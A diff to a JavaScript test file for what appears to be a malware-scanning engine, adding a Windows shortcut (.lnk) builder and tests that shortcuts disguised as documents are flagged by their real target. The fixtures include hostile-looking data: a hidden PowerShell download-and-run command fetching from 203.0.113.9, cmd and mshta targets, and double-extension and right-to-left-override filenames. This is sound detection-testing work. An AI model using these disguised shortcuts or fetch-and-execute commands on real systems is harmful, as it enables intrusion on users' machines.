@@ -22,6 +22,17 @@ function axml(strings) { // UTF-16 string pool
   const h = Buffer.alloc(36 + strings.length * 4); h.writeUInt16LE(3, 0); h.writeUInt16LE(8, 2); h.writeUInt16LE(1, 8); h.writeUInt16LE(28, 10); h.writeUInt32LE(strings.length, 16); h.writeUInt32LE(28 + strings.length * 4, 28);
   offs.forEach((v, i) => h.writeUInt32LE(v, 36 + i * 4)); return Buffer.concat([h, ...parts]);
 }
+// A Windows shortcut, written after Microsoft's specification [MS-SHLLINK]: only the parts named in o.
+function lnk(o) {
+  const h = Buffer.alloc(76), out = [h], u16 = (n) => { const b = Buffer.alloc(2); b.writeUInt16LE(n); return b; }, str = (s) => Buffer.concat([u16(s.length), Buffer.from(s, "utf16le")]); let f = 128;
+  h.writeUInt32LE(76, 0); Buffer.from("0114020000000000c000000000000046", "hex").copy(h, 4);
+  if (o.item) { f |= 1; const name = Buffer.from(o.item + "\0", "latin1"), it = Buffer.concat([u16(14 + name.length), Buffer.from([0x32, 0]), Buffer.alloc(10), name]); out.push(u16(it.length + 2), it, u16(0)); }
+  if (o.base) { f |= 2; const b = Buffer.from(o.base + "\0\0", "latin1"), l = Buffer.alloc(28); l.writeUInt32LE(28 + b.length, 0); l.writeUInt32LE(28, 4); l.writeUInt32LE(1, 8); l.writeUInt32LE(28, 16); l.writeUInt32LE(28 + b.length - 1, 24); out.push(l, b); }
+  if (o.rel) { f |= 8; out.push(str(o.rel)); } if (o.args) { f |= 32; out.push(str(o.args)); }
+  if (o.env) { f |= 512; const e = Buffer.alloc(788); e.writeUInt32LE(788, 0); e.writeUInt32LE(0xa0000001, 4); e.write(o.env, 8, "latin1"); e.write(o.env, 268, "utf16le"); out.push(e); }
+  h.writeUInt32LE(f, 20); out.push(Buffer.alloc(4)); return Buffer.concat(out);
+}
+
 (async () => {
   const sig = new E.SigDB(fs.readFileSync(path.join(__dirname, "../sig/signatures.bin")));
   const eicar = Buffer.from(E.eicarText());
@@ -68,6 +79,16 @@ function axml(strings) { // UTF-16 string pool
     assert.strictEqual(R.checkText("Your account has been suspended. Send me the verification code and pay with gift cards within 24h").level, "danger");
     assert(codes(await E.inspect("facture.pdf.exe", Buffer.from("MZ"), {})).includes("doubleExt")); assert(codes(await E.inspect("a\u202Ecod.exe", Buffer.from("MZ"), {})).includes("rtlo"));
     assert.strictEqual((await E.inspect("ملف\u200F.txt", Buffer.from("x"), {})).level, "ok");
+  });
+  await t("shortcuts are judged by where they lead, not by their name", async () => {
+    const T = "C:\\Users\\marti\\Documents\\", look = async (name, o) => { const v = await E.inspect(name, lnk(o), {}); return v.findings.filter((f) => f.level !== "info").map((f) => f.code).join(","); };
+    for (const n of ["annexe 2023.xlsx", "Avis de cotisation2022.pdf", "alpha-omega-repo.zip", "Autobiographie.docx", "photo.jpg"]) { assert.strictEqual(await look(n + ".lnk", { base: T + n }), "", n); assert.strictEqual(await look(n + ".lnk", { item: n }), "", n); assert.strictEqual(await look(n + ".lnk", { rel: "..\\Documents\\" + n }), "", n); }
+    const PS = "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe";
+    for (const o of [{ base: PS, args: "-w hidden -c calc" }, { item: "powershell.exe" }, { env: "%SystemRoot%\\System32\\cmd.exe", args: "/c start x" }, { rel: "..\\..\\mshta.exe" }, { base: T + "facture.pdf", env: PS }, { base: T + "facture.pdf", item: "cmd.exe" }, { base: "E:\\hidden\\payload.js" }, { base: "E:\\payload.scr" }, { base: PS + "." }, { base: T + "facture.pdf", args: "/c something" }]) assert(/fakeShortcut/.test(await look("facture.pdf.lnk", o)), JSON.stringify(o));
+    assert(/doubleExt/.test(codes(await E.inspect("facture.pdf.lnk", Buffer.from("MZ not a shortcut"), {})).join()));
+    assert.strictEqual(await look("Chrome.lnk", { base: "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe" }), ""); assert.strictEqual(await look("Setup.lnk", { base: "E:\\setup.exe" }), "shortcut");
+    assert(/sMalicious/.test(await look("Notes.lnk", { base: PS, args: "-w hidden -enc " + "QUFB".repeat(30) + "; iwr http://203.0.113.9/a | iex" })));
+    const seed = lnk({ base: T + "a.pdf", item: "a.pdf", rel: "a.pdf", args: "x", env: "%A%" }); for (let i = 0; i < 1500; i++) { const b = Buffer.from(seed); for (let k = 0; k < 5; k++) b[crypto.randomInt(b.length)] = crypto.randomInt(256); await E.inspect("a.pdf.lnk", b.subarray(0, crypto.randomInt(1, b.length)), {}); }
   });
   await t("paste guard: traps removed, real installers only warned about, ordinary text ignored", async () => {
     const lv = (x) => (R.pasteTrap(x) || { level: "ok" }).level;
